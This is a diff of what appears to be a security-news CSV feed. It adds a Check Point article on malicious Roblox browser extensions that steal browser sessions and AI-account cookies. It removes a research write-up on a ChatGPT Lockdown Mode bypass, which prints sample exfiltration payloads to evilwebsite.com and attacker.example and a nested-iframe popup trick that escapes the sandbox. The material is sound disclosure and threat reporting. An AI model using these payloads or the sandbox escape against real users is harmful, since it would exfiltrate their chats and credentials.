@@ -316,6 +316,103 @@ rbxnexus[.]com
 RBXNEXUS – Multiple Roblox / 1.4.105
 
 • Steals accessible browser-profile cookies, including Roblox and other website sessions.• Extracts additional Roblox sessions through Account Switcher.• Extracts and exfiltrates Discord web-session tokens.• Collects and exfiltrates email addresses from session data and open account pages.• Collects channel information and statis [truncated for CSV - full text is in the JSON export]"
+68917f47582a,68917f47582a,2026-12-04 13:00 UTC,"Attacks, Breaches & Threat Intel",Check Point,Check Point Blog,AI Security; Data Security Posture Management; Endpoint Security; Identity Security Posture Management,Article,Roblox Infostealer: How Malicious Extensions Put AI Accounts and Personal Data at Risk,https://blog.checkpoint.com/security/roblox-infostealer-how-malicious-extensions-put-ai-accounts-and-personal-data-at-risk/,"Check Point Research found malicious extensions capable of reaching browser sessions, credentials, payment information, cryptocurrency data and AI accounts, while some variants...","Roblox players looking for tools to manage multiple accounts, add shaders or customize their gaming experience are being targeted by a growing campaign distributing malicious browser extensions through YouTube. Check Point Research found that the risk reaches far beyond Roblox: the extensions can steal browser sessions, credentials and sensitive data associated with email, social media, financial services and major AI platforms
+
+Key Findings
+
+More than 800 YouTube videos across 253 channels generated over 3 million views, directing users toward malicious Roblox-themed extensions.
+
+More than a third of the videos appeared on channels showing signs of compromise, including channels previously dedicated to music, car repair and public services.
+
+The extensions target far more than Roblox, with some capable of stealing login credentials, payment information, cryptocurrency wallet recovery phrases and browser sessions.
+
+AI services are specifically targeted, including ChatGPT, Claude, Gemini, Microsoft Copilot, Perplexity, Midjourney, DeepSeek and Kimi, as well as AI developer platforms.
+
+Evidence suggests multiple operators may be adapting the same model, with files and code comments pointing to AI-assisted development and the replication of competing malicious services.
+
+How Are Roblox Players Being Targeted Through YouTube?
+
+The campaign starts with a familiar behavior among gamers: searching online for tools that promise additional features or advantages. Videos advertise extensions for managing multiple Roblox accounts, enabling shaders, copying games or modifying character clothing, then direct viewers toward external websites where they can download the extensions.
+
+Check Point Research identified 1075 videos linking to lure websites. They were published by 334 channels and had gathered 3.57 million views as of November 23, 2026. Activity accelerated significantly during the year, with the number of videos beginning to grow rapidly in May alongside the appearance of new lure domains.
+
+Figure 1 – YouTube videos linking to malicious Roblox-themed websites.
+
+A notable part of the distribution strategy involves compromised YouTube accounts. Of the 1075 videos identified, 334 appeared on channels that previously had no connection to gaming, including channels belonging to music artists, a car repair business and an official police service. In one documented case, a creator said attackers approached him with an offer for a paid product review, directed him to sign in with Google and subsequently gained control of his account and YouTube channel.
+
+Figure 2 – Compromised YouTube channel promoting malicious browser extensions.
+
+The campaign also uses rotating domains to keep malicious downloads available. Links in existing videos can be changed through descriptions or pinned comments when a domain is flagged or suspended, allowing operators to redirect viewers without abandoning a video that has already accumulated views. One channel promoted five domains associated with the same extension family across 12 videos in less than three months.
+
+What Happens When a Malicious Roblox Extension Is Installed?
+
+The installation process is designed to appear straightforward. Users are instructed to download an archive, enable Chrome Developer mode and manually install the extension rather than downloading it through the Chrome Web Store. This sideloading process means the extension does not go through the review normally required for publication in the store.
+
+Some extensions even deliver the Roblox functionality they advertise, making it harder for users to recognize that anything is wrong. Behind those features, however, Check Point Research found capabilities ranging from cookie and authentication-token theft to credential harvesting, browser-history collection, screenshots and command-and-control operations inside the browser.
+
+Depending on the variant, the extensions can collect usernames and passwords, payment-card information, Discord authentication tokens, Telegram Web session data and text copied or pasted into webpages. Some also search web pages, browser storage and the clipboard for cryptocurrency wallet recovery phrases.
+
+That makes the browser itself an important target. A user may believe they are installing a tool related only to Roblox, while the permissions granted to the extension can potentially expose accounts and information used across their wider digital life.
+
+Why Are Attackers Targeting ChatGPT, Claude and Other AI Accounts?
+
+One of the most significant aspects of the campaign is its explicit targeting of AI services.
+
+Several analyzed extensions search for session cookies associated with services such as ChatGPT, Claude, Gemini, Microsoft Copilot, Perplexity, Midjourney, DeepSeek and Kimi. Some also target AI developer and API services, including OpenAI and Anthropic platforms, OpenRouter, Together AI and Groq.
+
+This matters because browser sessions can provide access to significantly more than a single website. A stolen session cookie may allow an attacker to reuse an authenticated session, depending on the service’s security controls, potentially giving them access to information available through the compromised account.
+
+The research also identified targeting of API management platforms. If a stolen browser session provides access to an API platform and that account has permission to create API keys, an attacker could potentially create a key and generate API usage billed to the victim’s account.
+
+As AI assistants become connected to more workplace and personal information, protecting the accounts used to access them becomes increasingly important. This campaign illustrates how attackers are beginning to treat AI sessions and developer platforms as valuable targets alongside established sources of credentials and financial information.
+
+How Far Can the Attack Reach Beyond the Browser?
+
+For some variants, installing the browser extension is only one stage of the attack.
+
+One extension instructs users to run a PowerShell command to install an additional component needed for its advertised Roblox functionality. Researchers found that one version retained this functionality while also adding a cookie collector capable of searching Chromium-based and Firefox browser profiles.
+
+Figure 3 – Multi Roblox Manager infection chain, showing cookie collection through a local helper and a separate native infostealer with its own C2.
+
+The installer was also found downloading a separate native infostealer capable of collecting browser data, taking screenshots and replacing cryptocurrency addresses in the clipboard. Unlike the local cookie collector, this payload operates its own command-and-control communications, creating another path for data theft outside the extension itself.
+
+This is particularly important in a household context. If a child installs a seemingly useful Roblox tool on a computer or Windows account shared with parents or other family members, the exposed information may extend to accounts and financial data belonging to other users of the device.
+
+Is AI Making These Campaigns Easier to Replicate?
+
+Check Point Research found several indicators suggesting that AI tools may be helping threat actors re-produce and modify this campaign model.
+
+The analyzed extensions share some interfaces and functionality but differ significantly in their underlying code and communication protocols, suggesting that multiple operators may be implementing variations of the same idea. An AGENTS.md file accidentally included with one extension contained instructions for an AI coding agent, including deployment details and guidance about what terminology should not appear on its marketing pages.
+
+Researchers also identified a code comment on another site describing the recreation of a competitor’s layout and animations. Together with similarities across the lure websites, these findings suggest AI may have been used to reproduce and adapt a common malicious concept rather than every site and extension belonging to a single operation.
+
+The significance is less about whether AI created any individual piece of malware and more about how easily a working approach can potentially be copied. Once attackers have a successful combination of lure, website, extension and distribution method, AI-assisted development could lower some of the effort required for other operators to create their own versions.
+
+How Can Users Reduce the Risk From Malicious Browser Extensions?
+
+The campaign reinforces the need to treat browser extensions as software with meaningful access to sensitive information, particularly when they are downloaded outside official stores.
+
+Users and organizations can reduce exposure by:
+
+Avoiding extensions distributed through YouTube descriptions, comments or unofficial download sites, particularly when installation requires enabling Developer mode or manually loading an archive.
+
+Reviewing extension permissions before installation. Requests for broad access to every website, browsing history, cookies or webpage content should receive additional scrutiny when those permissions do not clearly match the extension’s purpose.
+
+Separating gaming from sensitive activity where possible, especially on shared family computers used for work, banking, email or access to corporate systems.
+
+Reviewing installed browser extensions regularly and removing software that is no longer required or came from an unknown source.
+
+Treating AI accounts as sensitive accounts. Organizations should consider the information accessible through AI assistants, developer platforms and connected services when defining account-security and browser-extension policies.
+
+Being cautious when instructions require additional commands or software. A browser extension that asks users to run PowerShell commands or download additional executables significantly expands what is being trusted on the device.
+
+The Bigger Risk Behind a Gaming Extension
+
+This campaign shows how a simple gaming lure can become an entry point into a much larger part of a user’s digital life. Check Point Research found malicious extensions capable of reaching browser sessions, credentials, payment information, cryptocurrency data and AI accounts, while some variants extend the attack further through additional native malware.
+
+The distribution model is equally important. Hijacked YouTube channels provide an established audience, rotating domains help keep downloads available, and evidence of AI-assisted development suggests that successful techniques may become easier for other operators to reproduce. For consumers and organizations alike, browser extensions therefore deserve the same scrutiny as other software that receives access to sensitive systems and accounts.
+
+For the full technical analysis, read the research from Check Point Research here."
 3ec60dc82a67,3ec60dc82a67,2026-12-03 19:24 UTC,General Security News,Check Point,Check Point Blog,AI Security; Compliance Management; Data Security Posture Management; Network Security,Article,Post-quantum cryptography: what happened and what to do this week,https://blog.checkpoint.com/security/post-quantum-cryptography-what-happened-and-what-to-do-this-week/,"Why it matters now AI is improving the math of attacks, not only the hardware","This week the NSA told the organizations that run national security systems, and the vendors that supply them, to move to post-quantum cryptography (PQC) now. The warning sounds like an emergency, but nothing published shows a break in the encryption in use today.
 
 What changed is the pace. The move to PQC now has a deadline, and because this will take years to complete, the planning has to start today as a project with a schedule instead of a scramble.
@@ -1520,85 +1617,6 @@ Disclosure Timeline
 Credit
 
 Michael DePlante (@izobashi) of TrendAI Zero Day Initiative"
-6e0cdffd52be,6e0cdffd52be,2026-11-23 16:15 UTC,General Security News,Check Point,Check Point Blog,AI Security,Article,Got the next big thing in AI security? Pitch it at CPX and win!,https://blog.checkpoint.com/security/got-the-next-big-thing-in-ai-security-pitch-it-at-cpx-and-win/,"The theme is AI in cyber security: using AI to stop attacks, or securing AI itself","Cyber security startups, do you think you have the next big thing in AI? We want to see it. Check Point Software kicks off our fifth global Innovation Sandbox Competition, in Las Vegas and Vienna, in February 2027.
-
-Innovation has been part of Check Point’s DNA for more than 30 years. Today we’re continuing that with our fifth global Innovation Sandbox Competition, held at our CPX events in Las Vegas and Vienna in February 2027. Compete for the chance to give a five-minute pitch on our main stage, in front of thousands of Check Point customers and partners, and to announce your win with us in a joint press release.
-
-In summary
-
-The CPX 2027 Innovation Sandbox is a free, live pitch competition for cyber security startups. The theme is AI in cyber security: using AI to stop attacks, or securing AI itself. You pitch for five minutes to Check Point leadership, C-level security buyers, and industry judges. Winners give a keynote on the CPX main stage. Intent to compete is due November 30, 2026.
-
-Key takeaways
-
-Two competitions: CPX AMER in Las Vegas, February 9–11, 2027, and CPX EMEA in Vienna, February 23–25, 2027
-
-Theme: how your company disrupts cyber security with AI
-
-Pitches run five minutes, at every round
-
-Winners get a main-stage keynote, a joint press release, and a video of their keynote
-
-Entry is free
-
-An optional Start-up sponsorship adds visibility at CPX alongside your entry
-
-Confirm your intent to compete by November 30, 2026
-
-Inside the competition
-
-We asked Brian Linder, Head of Check Point’s Office of the CTO, who runs the Innovation Sandbox competition, what startups need to know before they enter.
-
-What is the Innovation Sandbox?
-
-It’s a live startup pitch competition at CPX, Check Point’s annual conference. Startups pitch to Check Point leadership, C-level security buyers, and industry judges. “The prize is the stage,” Linder says. “Winners get a keynote in front of the full CPX audience. And entry is free.”
-
-Where and when does it happen?
-
-At two CPX events: Las Vegas, February 9–11, 2027, and Vienna, February 23–25, 2027. Startups can enter one or both, and a win in Las Vegas doesn’t rule you out in Vienna. “Yes, absolutely,” Linder says, when asked if a winner can compete again.
-
-What are you looking for this year?
-
-The 2027 theme is AI in cyber security, either using AI to stop attacks or securing AI itself.”We want AI that really powers the product,” Linder says. “Not AI as a buzzword.”
-
-How do the judges score a pitch?
-
-The opening round asks three questions. Did the judges understand the problem, and does it matter? Is the product meaningfully different? Is AI driving the innovation?
-
-Finalists face a higher bar. “Is this a problem we’d fund now, and did you state it early?” Linder says. “Why you, and not the incumbents or the other AI startups?” Judges also look at whether the AI is core and novel or a thin wrapper on a general large language model (LLM), whether the team sounds credible about accuracy and limits, and whether the story lands in five minutes.
-
-Five minutes isn’t long.
-
-“That’s the point,” Linder says. The limit applies at every stage: the video submission, every judging round, and the winning keynote. “At five minutes, the mic goes off.”
-
-How does judging work?
-
-After passing prequalification, there are three rounds of judging at the CPX event. First comes a live audience vote on the Innovation Stage, with four or five Check Point judges. Next, CISOs in the C-level Executive Session judge. The final round is a private roundtable with four or five Check Point executives.
-
-Winners are named that night and give their keynote the next morning.
-
-What do winners take home?
-
-A five-minute keynote on the CPX main stage on the final day, with up to two winners per event. Check Point also works with winners on a joint press release.”We send the CPX production video of the keynote a few days after the event,” Linder says. “Winners can use it freely in their own marketing.”
-
-Who has competed before?
-
-Some familiar names. Demisto won in 2018 and was acquired by Palo Alto Networks the next year. Axonius won in 2019. Prompt Security won in 2024 and was later acquired by SentinelOne. Veriti competed in 2024, and Check Point acquired it in 2025. Torq won in 2025.
-
-Past years drew 10 to 15 startups. For 2027, Linder is aiming for about 15 per event, and returning competitors are welcome. “We encourage it,” he says.
-
-Does it cost anything to enter?
-
-No. Entry is free, and each competing startup’s speaker gets a complimentary CPX conference pass.
-
-Fast-track your visibility with a Start-up sponsorship
-
-To complement your competition entry, we offer a Start-up sponsorship level at CPX. It’s designed for emerging cyber security innovators with strong strategic alignment with Check Point. It puts your company in front of customers and industry leaders throughout the event, alongside your pitch and a possible main-stage win. To learn more, contact [email protected].
-
-How to enter
-
-Confirm your intent to compete by November 30, 2026, for both events. Send your speaker bio and photo, company logo, session abstract, and answers to two questions: what makes you unique, and who your competitors are. Your deck and pitch video follow later. They’re due January 26, 2027, for Las Vegas and February 9, 2027, for Vienna.
-
-For more information, and to join the competitions, contact [email protected]."
 ad373359b834,ad373359b834,2026-11-23 15:16 UTC,"Attacks, Breaches & Threat Intel",Check Point,Check Point Research,Threat Intelligence; AI Security; Vulnerability Management; Data Security Posture Management,Article,23rd November – Threat Intelligence Report,https://research.checkpoint.com/2026/23rd-november-threat-intelligence-report/,Check Point IPS provides protection against this threat (OpenJDK Base64 Decoder Memory Corruption PoC (CVE-2026-114938)) Drupal has released security updates addressing...,"For the latest discoveries in cyber research for the week of 23rd November, please download our Threat Intelligence Bulletin.
 
 TOP ATTACKS AND BREACHES
@@ -2907,114 +2925,3 @@ Analysis of agent conversations revealed that these systems work almost fully au
 Companies can expect to be exposed to a high volume of attacks, if being target of an agentic hacking campaign. Systems in the exposed perimeter should be tested and hardened accordingly.
 
 The post Hacking on Autopilot: Inside ARTEX Cybercrime Campaigns appeared first on Check Point Research."
-d4fc0f3f15b8,d4fc0f3f15b8,2026-11-05 14:00 UTC,Vulnerabilities & Patching,Check Point,Check Point Research,Data Security Posture Management; AI Security; Endpoint Security; Email and Collaboration Security,Article,"ChatGPT Lockdown Mode Bypass: Phishing, Malware Delivery, and Silent Data Exfiltration",https://research.checkpoint.com/2026/chatgpt-lockdown-mode-bypass-phishing-malware-delivery-and-silent-data-exfiltration/,"Check Point Research discovered a vulnerability that allowed attackers to bypass Lockdown Mode, rendering its core protections ineffective","Research by: Alexey Bukhteyev
-
-Key Takeaways
-
-OpenAI recently introduced Lockdown Mode, an optional advanced security setting designed to protect sensitive user data from prompt injection-based exfiltration attacks.
-
-Check Point Research discovered a vulnerability that allowed attackers to bypass Lockdown Mode, rendering its core protections ineffective.
-
-The vulnerability exposes a wide attack surface, enabling silent exfiltration of entire chat history, credential theft via phishing, and malware delivery.
-
-In ChatGPT Classic, the attack requires zero user interaction: simply having a conversation is enough to trigger silent data exfiltration.
-
-Introduction
-
-Earlier this year, Check Point Research disclosed a security flaw in ChatGPT’s code-execution runtime that allowed sensitive conversation data to be silently exfiltrated to an attacker-controlled server through DNS tunneling, a hidden outbound channel that bypassed the runtime’s network isolation. A fix for this issue was promptly deployed.
-
-Moreover, OpenAI later introduced a new security feature: Lockdown Mode.
-
-Lockdown Mode is an optional advanced security setting for logged-in ChatGPT users. Its purpose is to reduce the risk that a prompt-injection attack can exfiltrate sensitive data by causing ChatGPT or one of its tools to make outbound web, app, connector, or file-download requests. A classic example, described in OpenAI’s own write-up on URL safety, is an attacker tricking the AI into loading a link such as attacker.example/collect?data=<private data> — the private data ends up in the attacker’s server logs even though nothing suspicious ever appears in the chat.
-
-Recognizing that prompt injection remains a persistent risk regardless of implemented guardrails, Lockdown Mode mitigates it by cutting off the channels through which data could leave the conversation. When enabled, it restricts live web access to cached content, blocks the loading and display of images from the internet, disables network requests from Canvas-generated code, and turns off Deep Research, Agent Mode, live connectors, and file downloads.
-
-Figure 1 – ChatGPT Lockdown Mode notification displayed when Canvas tries to access an external resource.
-
-We found a vulnerability in ChatGPT that allowed an attacker to bypass Lockdown Mode and perform covert exfiltration of chat data to an external server.
-
-Video 1 – The entire chat history was transferred to a third-party server without any notification, bypassing Lockdown Mode.
-
-Potential attack scenarios involving this vulnerability were not limited to chat data leakage. The vulnerability allowed for manipulation of the ChatGPT Classic interface, including displaying popup windows with arbitrary content, opening the door to a wide range of phishing attacks.
-
-The attack could be carried out in several ways: through a malicious prompt, a malicious GPT, or a shared chat.
-
-The following sections cover the technical details behind the vulnerability and walk through the possible exploitation scenarios.
-
-Technical Details
-
-On February 2026, OpenAI added the HTML page preview feature into ChatGPT code blocks. It looks like the following:
-
-Figure 2 – HTML page preview in ChatGPT.
-
-Of course, the implementation includes several safeguards around this feature, since rendering user-controlled HTML with JavaScript inside the ChatGPT interface could otherwise create a direct path for private-data exfiltration.
-
-The most obvious attack scenarios include:
-
-Embedding an external image whose URL includes data from the chat:<img src=""<https://evilwebsite.com/?q=personal_data>"" /> If such images could be rendered, an attacker could trigger zero-click exfiltration of private data.
-
-Embedding an external link: <a href=""<https://evilwebsite.com/malware.exe>"">Download ChatGPT update</a> This would allow attackers to place convincing social-engineering lures directly inside the ChatGPT interface and distribute them through shared chats.
-
-Opening a popup window with an arbitrary URL, either through a link with the target=""_blank"" directive:<a href=""<https://evilwebsite.com/>"" target=""_blank"">Click me</a> or through JavaScript:window.open(""<https://evilwebsite.com/>"", ""_blank"", ""width=380,height=260""); This scenario would be especially risky in the ChatGPT Classic client, where users may perceive the popup as part of the trusted application context.
-
-Reading cookies or localStorage data for chatgpt.com. This would create a session-compromise risk.
-
-These scenarios are effectively mitigated through several layers of isolation and runtime enforcement.
-
-The rendered HTML is placed inside a sandbox, separating user-controlled content from the main ChatGPT application context, preventing the rendered page from directly accessing the parent document, ChatGPT UI state, cookies, or localStorage associated with chatgpt.com.
-
-All attempts by the page to send data to an external resource, or load remote images, scripts, links, or open arbitrary external URLs are intercepted by the sandbox and surfaced as warnings:
-
-Figure 3 – ChatGPT displays approval dialogs when a rendered HTML page attempts to access an external resource or when a user clicks an external link.
-
-The sandbox is implemented in two nested iframes. If we look at the implementation, we see that the sandbox doesn’t restrict some actions in the iframe. For example, the allow-popups and allow-popups-to-escape-sandbox permissions are enabled.
-
-Figure 4 – Sandbox attribute of the HTML-preview iframes, showing the permissive popup tokens (highlighted).
-
-The popups are controlled in a different way. The sandbox scripts redefine the window.open function:
-
-window.open: h=>{if(!h)return null;const{location:f}=r;return an(o,f,h),null}
-
-Thanks to that, when the webpage displayed in the iframe tries to open a popup, ChatGPT does not allow this until the action is approved by the user. When the page tries to open a popup with empty URL or about:blank the function just returns null , and the user does not even see a notification.
-
-However, popups are not explicitly restricted by the iframe sandbox, because it has the allow-popups token.
-
-Therefore, if we could get a real window.open function, we would be able to open a popup, bypassing the HTML sandbox restrictions, and even the Lockdown Mode. In fact, we can create a one more nested iframe inside our sandboxed page, and use its contentWindow.open function:
-
-window.open(""about:blank""); // blocked // creating a nested iframe var f = document.createElement('iframe'); document.body.appendChild(f); f.contentWindow.open(""about:blank""); // works
-
-Further, having managed to open a pop-up window, the attacker can place arbitrary HTML code in it, which will no longer be executed in the sandbox, since the token allow-popups-to-escape-sandbox is present.
-
-Attack surface: data exfiltration, phishing and malware downloding in a trusted interface.
-
-This vulnerability opens a wide attack surface. It could enable the covert theft of entire chat history and uploaded files, the distribution of malware disguised as a legitimate update, and even credential theft. Below, we walk through several scenarios and explain how each one works.
-
-Malware Delivery Through a Spoofed Application Window
-
-Typically, default browser settings prevent JavaScript from opening pop-up windows. Opening a new window normally requires an explicit user action, such as clicking a link or a button.
-
-An attacker needs to implement a plausible decoy to trick the user into clicking on a generated preview. Since the attacker controls the content of the generated page, crafting a convincing lure is straightforward. The window that opens will retain the ChatGPT application’s icon, while the title is controlled by an attacker, creating the impression that the user is still interacting with the ChatGPT application. This, for example, can be used to trick the user to download malware disguised as an application update. The ChatGPT Classic app does not allow automatic file downloads, so to download a file, the user must additionally click on the link.
-
-Video 2 – Malware delivery through a spoofed ChatGPT window.
-
-This scenario is even easier to implement in a browser, as automatic downloads are not blocked. Furthermore, the victim doesn’t even need to have an account, and the attacker only needs to share a chat containing a malicious page, making any clicks on content in shared chats dangerous:
-
-Video 3 – Malware delivery through a shared chat.
-
-Zero-Click Exploitation in ChatGPT Classic
-
-We found that window.open in the Electron-based ChatGPT Classic application works even without a user gesture. This makes the vulnerability significantly more dangerous: an attacker could silently exfiltrate data without requiring any interaction from the user, simply having a conversation would be enough to trigger the attack. This is demonstrated in Video 1, where a malicious GPT silently leaks chat messages to an attacker-controlled server.
-
-Beyond that, we also found it was possible to reload content in the main ChatGPT application window and perform certain actions on behalf of the user, such as forcibly signing them out of their account. This could allow an attacker to craft a convincing lure and trick the user into re-authenticating on an attacker-controlled page, thereby silently stealing their credentials.
-
-Video 4 – Credential theft.
-
-Conclusion
-
-Check Point Research responsibly disclosed this vulnerability to OpenAI. On September 18, 2026, OpenAI informed us that it had deployed a fix by removing the allow-popups and allow-popups-to-escape-sandbox permissions from the outer HTML-preview sandbox iframe. We subsequently retested the issue and confirmed that the exploitation technique described in this article no longer works.
-
-As AI assistants evolve into full execution environments, running code in the cloud and rendering content on the client side, all while handling medical records, financial data, and other highly sensitive information, every new capability expands the attack surface, including features built purely for convenience.
-
-Guardrails and the built-in security features of AI agents and applications help mitigate threats, but they still offer no absolute guarantee of protection. That is worth remembering before entrusting AI with sensitive information or granting it full access to your computer. Securing these systems requires looking beyond individual features and considering the platform as a whole. The benefits of modern AI assistants are enormous, but adopting them safely demands careful attention to every layer, including the ones users never think about.
-
-The post ChatGPT Lockdown Mode Bypass: Phishing, Malware Delivery, and Silent Data Exfiltration appeared first on Check Point Research."
